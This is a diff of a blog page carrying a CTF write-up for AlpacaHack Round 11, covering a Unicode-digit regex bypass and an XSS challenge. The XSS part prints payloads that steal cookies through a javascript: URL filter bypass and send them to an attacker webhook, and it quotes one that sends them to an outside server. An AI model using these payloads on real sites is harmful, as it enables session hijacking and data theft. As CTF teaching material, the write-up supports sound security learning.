@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -485,7 +485,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>🎰 Slot Machine 🎰</p>
 <h3 id="analysis">Analysis</h3>
 <p>We are provided with the source code and the link to access a slot machine <a href="http://34.170.146.252:33352/" target="_blank">like</a> interface. There is an input field where we have to enter 10 numbers and then hit the slot machine to see if we hit the jackpot. Lets take a closer look at how all this works in the backend.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#a6e22e">@app.get</span>(<span style="color:#e6db74">&#34;/slot&#34;</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#a6e22e">@app.get</span>(<span style="color:#e6db74">&#34;/slot&#34;</span>)
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">slot</span>():
 </span></span><span style="display:flex;"><span>    candidates <span style="color:#f92672">=</span> validate(request<span style="color:#f92672">.</span>args<span style="color:#f92672">.</span>get(<span style="color:#e6db74">&#34;candidates&#34;</span>))
 </span></span><span style="display:flex;"><span>    print(<span style="color:#e6db74">&#34;validated candidates:&#34;</span>,candidates,flush<span style="color:#f92672">=</span><span style="color:#66d9ef">True</span>)
@@ -504,7 +504,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span>        }
 </span></span><span style="display:flex;"><span>    )
 </span></span></code></pre></div><p>The 10 numbers we input are passed into the candidates variable which is then ran through the <code>validate</code> function. The win condition, ie the condition to get the flag, is that we should get 15 7&rsquo;s as the result of <code>random.choices(candidates, k=num)</code>. Since the candidates list is under our control, lets see what validation is done on it and if there is any way to bypass that and send 10 7&rsquo;s to game the slot machine.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">validate</span>(value: str <span style="color:#f92672">|</span> <span style="color:#66d9ef">None</span>) <span style="color:#f92672">-&gt;</span> list[int]:
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">validate</span>(value: str <span style="color:#f92672">|</span> <span style="color:#66d9ef">None</span>) <span style="color:#f92672">-&gt;</span> list[int]:
 </span></span><span style="display:flex;"><span>    print(<span style="color:#e6db74">&#34;value in validate&#34;</span>,value,flush<span style="color:#f92672">=</span><span style="color:#66d9ef">True</span>)
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> value <span style="color:#f92672">is</span> <span style="color:#66d9ef">None</span>:
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">raise</span> BadRequest(<span style="color:#e6db74">&#34;Missing parameter&#34;</span>)
@@ -528,19 +528,20 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>If all these conditions are met then each character in <code>candidates</code> is returned as an integer array. To return an array, <code>int(x)</code> is being called on each character. This made me think whether passing something like &ldquo;7,7.1,7.2&rdquo; will work as int(7.1) is 7 but sadly &ldquo;.&rdquo; is not matched by the regex.</p>
 <h3 id="exploitation">Exploitation</h3>
 <p>Our goal is to send multiple 7&rsquo;s in any way so the next idea I had was if there are other characters, more specifically unicode characters, which will pass pythons <code>\d</code> regex check and be converted to 7 by <code>int(x)</code>. Instead of manually searching around/scripting to find unicode character 7&rsquo;s, ChatGPT was kind enough to give me one to test out my theory - <code>٧</code>(Arabic-Indic digit 7)
-<img src="image.png" alt="pythonunicodetest">
+<img src="/posts/round11-alpacahack2025/image.png" alt="pythonunicodetest">
 Testing it out in python proves our hypothesis that other unicode characters qualifies as digit and if we can find 9 more like the one above, we can solve the challenge. Once again, ChatGPT came in clutch and gave me a few more Unicode 7&rsquo;s, albeit after having a few hallucinations and giving me the same characters over and over again 🫠.
-<img src="image-1.png" alt="9 7s">
+<img src="/posts/round11-alpacahack2025/image-1.png" alt="9 7s">
 I managed to get 9 unique 7&rsquo;s after some filtering - <code> ७౭৭٧૭۷୭௭7</code></p>
 <p>Since luck is on our side now(even though not fully as we lack 1 character) and cuz this challenge is about gambling anyway, I went ahead and submitted the above characters plus a random digit. A couple of slots later, we get the flag!
-<img src="image-2.png" alt="alt text"></p>
+<img src="/posts/round11-alpacahack2025/image-2.png" alt="alt text"></p>
 <h3 id="final-exploit">Final Exploit</h3>
 <ol>
 <li>Submit <code>७౭৭٧૭۷୭௭71</code> -&gt; get flag.</li>
 </ol>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>http://34.170.146.252:33352/slot?candidates=%E0%A5%AD%E0%B1%AD%E0%A7%AD%D9%A7%E0%AB%AD%DB%B7%E0%AD%AD%E0%AF%AD71
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>http://34.170.146.252:33352/slot?candidates=%E0%A5%AD%E0%B1%AD%E0%A7%AD%D9%A7%E0%AB%AD%DB%B7%E0%AD%AD%E0%AF%AD71
 </span></span></code></pre></div><blockquote>
-<p>Flag = Alpaca{what_i5_your_f4vorite_s3ven?}</p></blockquote>
+<p>Flag = Alpaca{what_i5_your_f4vorite_s3ven?}</p>
+</blockquote>
 <hr>
 <h2 id="redirector">Redirector</h2>
 <p><strong>Challenge points</strong>: 341
@@ -549,7 +550,7 @@ I managed to get 9 unique 7&rsquo;s after some filtering - <code> ७౭৭٧૭
 <p>It&rsquo;s just a redirector.</p>
 <h3 id="analysis-1">Analysis</h3>
 <p>We are provided with source code, challenge url and admin bot url. Upon inspecting the given source code, we can see that this is a pure client side challenge with the backend just being nodejs with fastify hosting an index.html file. The bot also is very straightforward - it visits any url provided and closes the page after 5 seconds. The flag is in a cookie on the APP_HOST url which is just <code>http://redirector:3000</code>. httpOnly flag is not set, hence our goal seems to be to get XSS on the redirector app domain and extract the flag using <code>document.cookie</code></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#66d9ef">try</span> {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#66d9ef">try</span> {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">await</span> <span style="color:#a6e22e">context</span>.<span style="color:#a6e22e">setCookie</span>({
 </span></span><span style="display:flex;"><span>      <span style="color:#a6e22e">name</span><span style="color:#f92672">:</span> <span style="color:#e6db74">&#34;FLAG&#34;</span>,
 </span></span><span style="display:flex;"><span>      <span style="color:#a6e22e">value</span><span style="color:#f92672">:</span> <span style="color:#a6e22e">FLAG</span>,
@@ -565,7 +566,7 @@ I managed to get 9 unique 7&rsquo;s after some filtering - <code> ७౭৭٧૭
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">console</span>.<span style="color:#a6e22e">error</span>(<span style="color:#a6e22e">e</span>);
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>Now lets take a look at the main functionality offered. It&rsquo;s just a Redirector app which takes a URL and redirects the user to the URL provided.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span>&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span>&gt;
 </span></span><span style="display:flex;"><span>    (() =&gt; {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">const</span> <span style="color:#a6e22e">next</span> <span style="color:#f92672">=</span> <span style="color:#66d9ef">new</span> <span style="color:#a6e22e">URLSearchParams</span>(<span style="color:#a6e22e">location</span>.<span style="color:#a6e22e">search</span>).<span style="color:#a6e22e">get</span>(<span style="color:#e6db74">&#34;next&#34;</span>);
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (<span style="color:#f92672">!</span><span style="color:#a6e22e">next</span>) <span style="color:#66d9ef">return</span>;
@@ -592,13 +593,13 @@ I managed to get 9 unique 7&rsquo;s after some filtering - <code> ७౭৭٧૭
 </ul>
 <h3 id="exploitation-1">Exploitation</h3>
 <p>Since the URL protocol is not being checked, we can use <code>javascript://</code> urls.
-<img src="image-3.png" alt="javascript alert"></p>
+<img src="/posts/round11-alpacahack2025/image-3.png" alt="javascript alert"></p>
 <p>Using this we have to find a way to bypass the restrictions and be able to perform XSS. <code>eval</code> is blocked so any path using other encodings or <code>String.fromCharCode</code> does not work here. Certain blocked characters can be <a href="https://book.jorianwoltjer.com/languages/javascript#inside-a-string" target="_blank">bypassed in Javascript</a> using unicode but for that we need to able to send the <code>\</code> backslash character which is blocked by the regex.</p>
 <p>This is where I got stuck for a long time during the CTF and the solution that I was closest to and liked the most is <a href="https://blog.maple3142.net/2025/05/17/alpacahack-round-11-writeups/en/" target="_blank">this</a> so i&rsquo;ll be using it as a reference.</p>
 <p>A peculiar thing to note in the regex check is the use of <code>parts.slice(1)</code> on the URL parts which is basically done to remove the <code>/?#</code> characters from the parts extracted.
-<img src="image-4.png" alt="url slicing">
+<img src="/posts/round11-alpacahack2025/image-4.png" alt="url slicing">
 This becomes useful to us in the case of javascript uris.
-<img src="image-5.png" alt="javascriptslice">
+<img src="/posts/round11-alpacahack2025/image-5.png" alt="javascriptslice">
 The first character of our payload gets sliced out and hence is not being subjected to the regex check. This means that the first character is completely under our control and we are able to send <code>\</code> such that unicode character <code>\u0065</code> can be sent. This lets us do <code>javascript%3A\u0065val(alert(1))</code> which is <code>eval(alert(1))</code> and it bypasses the keyword check.</p>
 <p>Using this we can try to eval(btoa(&ldquo;payload&rdquo;)) but <code>&quot;</code> is needed so that does not work. Or eval(String.fromCharCode()) but <code>.</code> is not allowed(there is a bypass for this using with() which is used by <a href="https://nanimokangaeteinai.hateblo.jp/entry/2025/05/17/185012#f-f7e266ef" target="_blank">other writeups</a>)</p>
 <p>Here is where an interesting functionality of <code>javascript:/</code> uri comes into play. According to the <a href="https://html.spec.whatwg.org/multipage/browsing-the-web.html#evaluate-a-javascript:-url" target="_blank">spec</a>:</p>
@@ -619,42 +620,44 @@ The first character of our payload gets sliced out and hence is not being subjec
 URL targetNavigable&rsquo;s active document&rsquo;s URL<br>
 header list « (<code>Content-Type</code>, <code>text/html;charset=utf-8</code>) »<br>
 body the UTF-8 encoding of result, as a body</li>
-</ol></blockquote>
+</ol>
+</blockquote>
 <p>If the expression we supplied to the <code>javascript:</code> uri evaluates to a String then that is set as <code>result</code> and <code>result</code> is returned as a response <code>body</code>
-<img src="image-6.png" alt="showresponse"></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#a6e22e">lmao</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;&lt;h1&gt;ok&lt;/h1&gt;&#34;</span>
+<img src="/posts/round11-alpacahack2025/image-6.png" alt="showresponse"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#a6e22e">lmao</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;&lt;h1&gt;ok&lt;/h1&gt;&#34;</span>
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">location</span>.<span style="color:#a6e22e">href</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;javascript:lmao&#34;</span>
 </span></span></code></pre></div><p>I executed the above javascript on my console and <code>&lt;h1&gt;ok&lt;/h1&gt;</code> got rendered as html. This is useful to us given we have control over html rendered using any variable.</p>
 <p>Another blocked keyword which we can now use with the unicode bypass is <code>name</code> as <code>\u006eame</code> which is <code>window.name</code>. We can set the <code>name</code> of our window to anything and using the technique mentioned above, if we set it to xss payload to exfiltrate cookie, we can get the flag.
-<img src="image-8.png" alt="localtest"></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#a6e22e">name</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&lt;script&gt;window.location=&#34;&lt;webhook_url&gt;/flag&#34;+document.domain&lt;\/script&gt;&#39;</span>
+<img src="/posts/round11-alpacahack2025/image-8.png" alt="localtest"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#a6e22e">name</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&lt;script&gt;window.location=&#34;&lt;webhook_url&gt;/flag&#34;+document.domain&lt;\/script&gt;&#39;</span>
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">location</span>.<span style="color:#a6e22e">href</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;javascript:name&#34;</span>
 </span></span></code></pre></div><p>Testing this locally results in us getting a request to attacker controlled webhook server.</p>
 <h3 id="final-exploit-1">Final Exploit</h3>
 <ol>
 <li>host the following script on attacker controlled server/webhook</li>
 </ol>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span>&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span>&gt;
 </span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">name</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&lt;script&gt;window.location=&#34;&lt;webhook_url&gt;/flag?&#34;+document.cookie&lt;\/script&gt;&#39;</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">location</span> <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;http://redirector:3000/?next=javascript%3A\\u006eame&#39;</span>
 </span></span><span style="display:flex;"><span>&lt;/<span style="color:#f92672">script</span>&gt;
 </span></span></code></pre></div><ol start="2">
 <li>Send server/webhook link to admin bot.
-<img src="image-7.png" alt="flaginwebhook"></li>
+<img src="/posts/round11-alpacahack2025/image-7.png" alt="flaginwebhook"></li>
 </ol>
 <blockquote>
-<p>Flag = Alpaca{An_0pen_redirec7_is_definite1y_a_vuln3rability}</p></blockquote>
+<p>Flag = Alpaca{An_0pen_redirec7_is_definite1y_a_vuln3rability}</p>
+</blockquote>
 <hr>
 <h4 id="other-exploits">Other exploits</h4>
 <p>Lets take a quick look at the few other techniques used to solve this challenge as seen here - <a href="https://alpacahack.com/ctfs/round-11/writeups" target="_blank">https://alpacahack.com/ctfs/round-11/writeups</a>:</p>
 <p>Multiple solutions make use of the <code>with</code> <a href="https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Statements/with" target="_blank">statement in javascript</a>. With it we can specify an object as the default object and the statements following <code>with</code> statement will refer to the methods without specifying an object. Using this technique, we can do <code>String.fromCharCode</code>
-<img src="image-9.png" alt="get string.fromCharCode working">.
+<img src="/posts/round11-alpacahack2025/image-9.png" alt="get string.fromCharCode working">.
 And to construct a payload like <code>name</code>, we can use <code>String.concat</code> to create payload:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#66d9ef">with</span>(String)<span style="color:#66d9ef">with</span>(String())<span style="color:#66d9ef">with</span>(<span style="color:#a6e22e">concat</span>(<span style="color:#a6e22e">fromCharCode</span>(<span style="color:#ae81ff">110</span>)))<span style="color:#66d9ef">with</span>(<span style="color:#a6e22e">concat</span>(<span style="color:#a6e22e">fromCharCode</span>(<span style="color:#ae81ff">97</span>)))<span style="color:#66d9ef">with</span>(<span style="color:#a6e22e">concat</span>(<span style="color:#a6e22e">fromCharCode</span>(<span style="color:#ae81ff">109</span>)))<span style="color:#a6e22e">concat</span>(<span style="color:#a6e22e">fromCharCode</span>(<span style="color:#ae81ff">101</span>))
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-js" data-lang="js"><span style="display:flex;"><span><span style="color:#66d9ef">with</span>(String)<span style="color:#66d9ef">with</span>(String())<span style="color:#66d9ef">with</span>(<span style="color:#a6e22e">concat</span>(<span style="color:#a6e22e">fromCharCode</span>(<span style="color:#ae81ff">110</span>)))<span style="color:#66d9ef">with</span>(<span style="color:#a6e22e">concat</span>(<span style="color:#a6e22e">fromCharCode</span>(<span style="color:#ae81ff">97</span>)))<span style="color:#66d9ef">with</span>(<span style="color:#a6e22e">concat</span>(<span style="color:#a6e22e">fromCharCode</span>(<span style="color:#ae81ff">109</span>)))<span style="color:#a6e22e">concat</span>(<span style="color:#a6e22e">fromCharCode</span>(<span style="color:#ae81ff">101</span>))
 </span></span></code></pre></div><p>To get this payload to render in the dom, we can use <code>document.createRange().createContextualFragment</code></p>
 <p>Another variation of this can be seen below which can use setTimeout to evaluate the string
 <a href="https://zenn.dev/claustra01/articles/4fdad6b096fe41" target="_blank">https://zenn.dev/claustra01/articles/4fdad6b096fe41</a></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span>script <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;location.href=&#39;https://ctf-server.claustra01.net?&#39;+document.cookie;&#34;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span>script <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;location.href=&#39;https://ctf-server.claustra01.net?&#39;+document.cookie;&#34;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>encoded <span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;with(String)with(fromCharCode())&#34;</span> 
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> c <span style="color:#f92672">in</span> script[:<span style="color:#f92672">-</span><span style="color:#ae81ff">1</span>]:
@@ -665,10 +668,10 @@ And to construct a payload like <code>name</code>, we can use <code>String.conca
 </span></span><span style="display:flex;"><span>print(url)
 </span></span></code></pre></div><p>Another interesting solution was
 <a href="https://gist.github.com/parrot409/9e87e7add57cbe543e03678a9f9aa806" target="_blank">https://gist.github.com/parrot409/9e87e7add57cbe543e03678a9f9aa806</a></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">meta</span> <span style="color:#a6e22e">name</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;referrer&#34;</span> <span style="color:#a6e22e">content</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;unsafe-url&#34;</span> /&gt;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">meta</span> <span style="color:#a6e22e">name</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;referrer&#34;</span> <span style="color:#a6e22e">content</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;unsafe-url&#34;</span> /&gt;
 </span></span><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span>&gt;
 </span></span><span style="display:flex;"><span> <span style="color:#75715e">// current src: ?%0aalert()
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span><span style="color:#a6e22e">location</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;http://34.170.146.252:48709/?next=javascript:with(document)setTimeout(decodeURIComponent(referrer))&#34;</span>
+</span></span></span><span style="display:flex;"><span><span style="color:#a6e22e">location</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;http://34.170.146.252:48709/?next=javascript:with(document)setTimeout(decodeURIComponent(referrer))&#34;</span>
 </span></span><span style="display:flex;"><span>&lt;/<span style="color:#f92672">script</span>&gt;
 </span></span></code></pre></div><p>use referrer as an attacker controlled variable and use setTimeout instead of the blocked eval to execute js.</p>
   
